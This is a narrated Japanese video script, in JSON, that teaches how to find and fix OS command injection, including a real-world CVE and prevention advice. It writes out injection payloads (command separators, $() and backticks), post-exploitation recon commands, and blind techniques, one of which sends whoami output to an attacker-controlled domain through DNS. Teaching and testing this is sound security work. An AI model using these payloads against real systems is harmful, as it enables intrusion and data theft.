@@ -1,0 +1,171 @@
+{
+  "title": "OSコマンドインジェクションを見つけるまで",
+  "date": "2026-12-14",
+  "voice": "ja-JP-NanamiNeural",
+  "scenes": [
+    {
+      "type": "title",
+      "series": "OS COMMAND INJECTION",
+      "eyebrow": "SHELL INJECTION",
+      "title": "サーバーにコマンドを通すまで",
+      "chips": ["OSコマンドインジェクション", "blind検出", "メタ文字"],
+      "narration": "今日は、オーエスコマンドインジェクションです。アプリが裏でシェルを呼ぶとき、利用者の入力がそのまま混ざると、別のコマンドを足せてしまう。見つけ方と、出力が返らない場合の確かめ方、そして防ぎ方までを、診断の手順で追います。",
+      "captions": [
+        "OSコマンドインジェクション",
+        "入力がシェルに混ざる欠陥",
+        "見つけ方と直し方を追う"
+      ]
+    },
+    {
+      "series": "RECON",
+      "eyebrow": "WHERE IT HIDES",
+      "title": "シェルを呼びそうな入口を探す",
+      "chips": ["偵察"],
+      "note": "<b>裏で外部プログラムを呼びそうな機能</b><div class=\"tlist\"><div><span class=\"n\">•</span>ping / traceroute、ネットワーク診断</div><div><span class=\"n\">•</span>画像・動画の変換（ImageMagick・ffmpeg）、PDF 生成</div><div><span class=\"n\">•</span>バックアップ、アーカイブ展開、メール送信</div></div><div class=\"chk\">引数になりそうなのは <b>ホスト名・ファイル名・URL・宛先</b></div>",
+      "narration": "まず偵察です。狙うのは、裏で外部のプログラムを呼びそうな機能。ピングやトレースルートなどのネットワーク診断、画像や動画の変換、ピーディーエフ生成、バックアップ、アーカイブ展開、メール送信です。引数になりそうなのは、ホスト名、ファイル名、ユーアールエル、宛先。ここに入力が流れ込むなら、注入を疑います。",
+      "captions": [
+        "シェルを呼びそうな機能を探す",
+        "ping・変換・PDF・バックアップ",
+        "引数はホスト名・ファイル名・URL"
+      ]
+    },
+    {
+      "series": "HOW IT WORKS",
+      "eyebrow": "ACADEMY EXAMPLE",
+      "title": "在庫確認の例：引数がシェルに渡る",
+      "chips": ["仕組み"],
+      "log": {
+        "head": "裏で組み立てられるコマンド（Academy の例）",
+        "rows": [
+          "GET /stockStatus?productID=381&storeID=29",
+          "↓ アプリが組み立てる",
+          {"t": "stockreport.pl 381 29", "hl": true}
+        ]
+      },
+      "note": "<b>productID</b> をそのまま引数に差し込んでいる。利用者が値を自由に書けるなら、そこにシェルの区切り文字を混ぜられる。",
+      "narration": "ウェブセキュリティアカデミーの例で仕組みを見ます。在庫確認が、プロダクトアイディーとストアアイディーを受け取り、裏でストックレポートというスクリプトを、ストックレポート・三八一・二九のように起動します。問題は、プロダクトアイディーの値を、そのまま引数に差し込んでいること。利用者が値を自由に書けるので、ここにシェルの区切り文字を混ぜられます。",
+      "captions": [
+        "productID をそのまま引数に",
+        "裏で stockreport.pl 381 29",
+        "値にシェルの区切りを混ぜられる"
+      ]
+    },
+    {
+      "series": "TAMPER",
+      "eyebrow": "CONFIRM WITH ECHO",
+      "title": "試す：区切り文字と echo で確かめる",
+      "chips": ["検証"],
+      "chars": "hacker",
+      "log": {
+        "head": "Burp Repeater · productID を書き換え",
+        "rows": [
+          {"t": "productID=381", "hl": true}
+        ],
+        "edit": {
+          "before": "productID=381",
+          "after": "productID=381",
+          "inject": " & echo aiwefwlguh &"
+        }
+      },
+      "note": "実行される行は <code>stockreport.pl & echo aiwefwlguh & 29</code>。<code>&</code> はコマンド区切りなので、3 つの命令が順に走る（元スクリプト → <b>echo</b> → 余った <code>29</code>）。",
+      "narration": "バープのリピーターで、プロダクトアイディーの末尾に、アンパサンド・エコー・一意な文字列・アンパサンドを足します。緑が足した部分です。すると実行される行は、ストックレポート・アンパサンド・エコー・一意文字列・アンパサンド・二九になる。アンパサンドはコマンド区切りなので、三つの命令が順に走ります。引数を失った元スクリプト、足したエコー、そして余った二九です。",
+      "captions": [
+        "末尾に & echo <一意> & を足す",
+        "& はコマンド区切り",
+        "3つの命令が順に走る"
+      ]
+    },
+    {
+      "series": "TAMPER",
+      "eyebrow": "SIGNAL",
+      "title": "当たりの合図と、最初の偵察コマンド",
+      "chips": ["当たり"],
+      "log": {
+        "head": "応答に出れば in-band で実行された",
+        "rows": [
+          "Error - productID was not provided",
+          {"t": "aiwefwlguh", "hl": true},
+          "29: command not found"
+        ]
+      },
+      "note": "<b>当たったら素性だけ確認</b><div class=\"tlist\"><div><span class=\"n\">•</span>実行ユーザー：<code>whoami</code></div><div><span class=\"n\">•</span>OS：Linux <code>uname -a</code> / Windows <code>ver</code></div><div><span class=\"n\">•</span>ネットワーク：<code>ifconfig</code> / <code>ipconfig /all</code>、<code>netstat -an</code>、<code>ps -ef</code> / <code>tasklist</code></div></div>",
+      "narration": "応答を見ます。足した一意な文字列が、そのまま本文に出れば、イン・バンド、つまり出力が返る形で実行できたということです。当たったら、素性だけ確認します。実行ユーザーはワンアイ、オーエスはリナックスならユーネーム・エー、ウィンドウズならバー。ネットワークはアイエフコンフィグやアイピーコンフィグ・オール、ネットスタット、プロセス一覧。まず、誰として、どこで動いているかを押さえます。",
+      "captions": [
+        "一意文字列が応答に出れば実行成功",
+        "whoami で実行ユーザー",
+        "uname -a / ver で環境",
+        "素性だけ確認して止める"
+      ]
+    },
+    {
+      "series": "BLIND",
+      "eyebrow": "NO OUTPUT RETURNED",
+      "title": "出力が返らない blind をどう見るか",
+      "chips": ["blind"],
+      "note": "<b>echo が使えないとき</b>（問い合わせフォームが裏で <code>mail</code> を呼ぶなど）<div class=\"tlist\"><div><span class=\"n\">①</span>時間遅延：<code>& ping -c 10 127.0.0.1 &</code>（約10秒）。回数で遅延を調整し応答時間を測る</div><div><span class=\"n\">②</span>書き出し：<code>& whoami > /var/www/static/whoami.txt &</code> を仕込み <code>/whoami.txt</code> を開く</div><div><span class=\"n\">③</span>OAST：<code>& nslookup &lt;一意&gt;.自分のドメイン &</code> で DNS 着信を見る。<code>`whoami`</code> をサブドメインに埋めれば出力を外へ</div></div>",
+      "narration": "出力が応答に返らない、ブラインドの場合です。問い合わせフォームが裏でメールを呼ぶような処理では、エコーの結果が見えません。そこで三つ。一つ、時間遅延。ピング・シー・十・ループバックで約十秒止め、回数を変えて応答時間を測る。二つ、書き出し。ワンアイの結果をウェブルート配下のファイルに書き、そのユーアールエルを開く。三つ、オーアスト。エヌエスルックアップで自分のドメインにディーエヌエス着信を起こし、バッククォートのワンアイをサブドメインに埋めれば、出力そのものを外へ持ち出せます。",
+      "captions": [
+        "出力が返らない=blind",
+        "① 時間遅延 ping -c 10 で測る",
+        "② ファイルに書いてURLで取得",
+        "③ OAST で DNS 着信を見る"
+      ]
+    },
+    {
+      "series": "METACHARS",
+      "eyebrow": "WAYS OF INJECTING",
+      "title": "使えるメタ文字を一通り",
+      "chips": ["メタ文字"],
+      "note": "<div class=\"cmp\"><div class=\"col ok\"><div class=\"h\">Windows / Unix 共通</div><div class=\"it\"><code>&</code> <code>&&</code> <code>|</code> <code>||</code>（前を区切って別コマンド）</div></div><div class=\"col ng\"><div class=\"h\">Unix だけ / インライン</div><div class=\"it\"><code>;</code> と改行 <code>0x0a</code></div><div class=\"it\">インライン実行 <code>`…`</code> と <code>$(…)</code>（引用符内でも展開）</div></div></div><div class=\"chk\">入力が引用符の中なら、先に <code>\"</code>/<code>'</code> で閉じてから</div>",
+      "narration": "注入に使えるメタ文字です。ウィンドウズとユニックス共通の区切りは、アンパサンド、ダブルアンパサンド、パイプ、ダブルパイプ。前のコマンドを区切って別コマンドを足します。ユニックスだけで効くのが、セミコロンと改行。そしてインライン実行の、バッククォートとダラー・カッコ。これは引数の中で注入コマンドを実行し、その出力を元コマンドに埋め込むもので、引用符の中でも展開されるのが厄介です。入力が引用符の中にあるときは、先にダブルクォートやシングルクォートで閉じてから区切ります。",
+      "captions": [
+        "共通: & && | ||",
+        "Unixのみ: ; と改行 0x0a",
+        "インライン: `…` と $(…)",
+        "引用符内は先に閉じる"
+      ]
+    },
+    {
+      "series": "REAL WORLD",
+      "eyebrow": "FILENAME → SHELL",
+      "title": "実例：ファイル名がシェルに渡る",
+      "chips": ["実例"],
+      "note": "<b>FileRun 2026.2.0 まで（CVE-2026-14863, CWE-78）</b><div class=\"tlist\"><div><span class=\"n\">•</span>サムネイル生成が、アップロード名を <code>ffmpeg -i \"&lt;パス&gt;\"</code> と組み立て PHP の <code>exec()</code>（/bin/sh -c 経由）へ</div><div><span class=\"n\">•</span>二重引用符は語の分割を防ぐだけで <code>$()</code> の展開は止めない → 名前に埋めたコマンド置換が <b>www-data</b> で実行</div><div><span class=\"n\">•</span>出力は返らない＝<b>blind</b>。だから OAST / connect-back で確かめる</div><div class=\"chk\">ファイル名チェックは「パス区切り・ワイルドカード」を弾くだけで、シェルの安全性を見ていなかった</div></div>",
+      "narration": "読めた実例です。ファイルランの二千二十六・二・〇まで、シーブイイー二〇二六・一四八六三。サムネイル生成が、アップロードしたファイル名を、エフエフエムペグ・アイ・ダブルクォート・パスの形で組み立て、ピーエイチピーのエグゼックに渡していました。エグゼックはスラッシュビンエスエイチ経由で動きます。二重引用符は語の分割を防ぐだけで、ダラー・カッコの展開は止めない。だからファイル名に埋めたコマンド置換が、ダブルユーダブルユーダブルユー・データの権限で実行されました。しかも出力は返らないブラインドなので、確認にはオーアストやコネクトバックを使います。ファイル名のチェックは、パス区切りやワイルドカードを弾くだけで、シェルの安全性を見ていませんでした。",
+      "captions": [
+        "FileRun CVE-2026-14863",
+        "ファイル名→ffmpeg→exec()",
+        "二重引用符は $() を止めない",
+        "blind なので OAST で確認"
+      ]
+    },
+    {
+      "series": "FIX",
+      "eyebrow": "HOW TO PREVENT",
+      "title": "直し方：そもそもシェルを呼ばない",
+      "chips": ["防御"],
+      "note": "<div class=\"tlist\"><div><span class=\"n\">①</span><b>OS コマンドを呼ばない</b>。多くは安全なプラットフォーム API で足りる</div><div><span class=\"n\">②</span>避けられないなら <b>入力検証</b>（許可リスト・数値のみ・英数字のみ）</div><div><span class=\"n\">③</span>シェルを起こさない API（引数配列で起動、例 <code>proc_open</code> の配列形）。<b>エスケープ頼みは非推奨</b>（消し漏れが起きる）</div></div><div class=\"chk\">FileRun の修正提言も「escapeshellarg、より良くは proc_open で配列渡し」。a2ps（CVE-2026-150712）も popen のエスケープ漏れが原因</div>",
+      "narration": "直し方です。アカデミーの本筋は、そもそもオーエスコマンドを呼ばないこと。多くの機能は、安全なプラットフォームのエーピーアイで足ります。避けられないなら、許可リストや、数値のみ、英数字のみといった入力検証をかける。そして、シェルを起こさないエーピーアイ、たとえば引数を配列で渡すプロック・オープンの形を使う。エスケープ頼みは、消し漏れが起きるので推奨されません。ファイルランの修正提言も、エスケープシェルアーグ、より良くはプロック・オープンの配列渡しでした。エー・ツー・ピーエスの欠陥も、ポップンに渡す前のエスケープ漏れが原因です。",
+      "captions": [
+        "①そもそもOSコマンドを呼ばない",
+        "②避けられないなら許可リスト",
+        "③シェルを起こさないAPI(配列渡し)",
+        "エスケープ頼みは非推奨"
+      ]
+    },
+    {
+      "series": "CHECKLIST",
+      "eyebrow": "SUMMARY",
+      "title": "チェックリスト",
+      "chips": ["まとめ"],
+      "note": "<div class=\"tlist\"><div><span class=\"n\">1</span>シェルを呼びそうな入口（ホスト名/ファイル名/URL）を洗う</div><div><span class=\"n\">2</span><code>& echo &</code> で実行確認 → 当たれば <code>whoami</code> だけ</div><div><span class=\"n\">3</span>反応が無ければ blind：時間遅延・書き出し・OAST</div><div><span class=\"n\">4</span>区切りと <code>$()</code>・バッククォートを一通り試す</div><div><span class=\"n\">5</span>防御は「シェルを呼ぶか」で評価。許可リストでなければ指摘</div></div>",
+      "narration": "まとめのチェックリストです。一つ、シェルを呼びそうな入口を洗う。二つ、アンパサンド・エコーで実行を確認し、当たればワンアイだけ。三つ、反応が無ければブラインドとみて、時間遅延、書き出し、オーアストで確かめる。四つ、区切り文字と、ダラー・カッコ、バッククォートを一通り試す。五つ、防御は、シェルを呼んでいるかで評価し、許可リストでなければ指摘する。この手順で、オーエスコマンドインジェクションの入口はだいたい押さえられます。",
+      "captions": [
+        "①入口を洗う",
+        "②& echo & で確認→whoami",
+        "③blindは遅延・書き出し・OAST",
+        "④防御はシェルを呼ぶかで評価"
+      ]
+    }
+  ]
+}
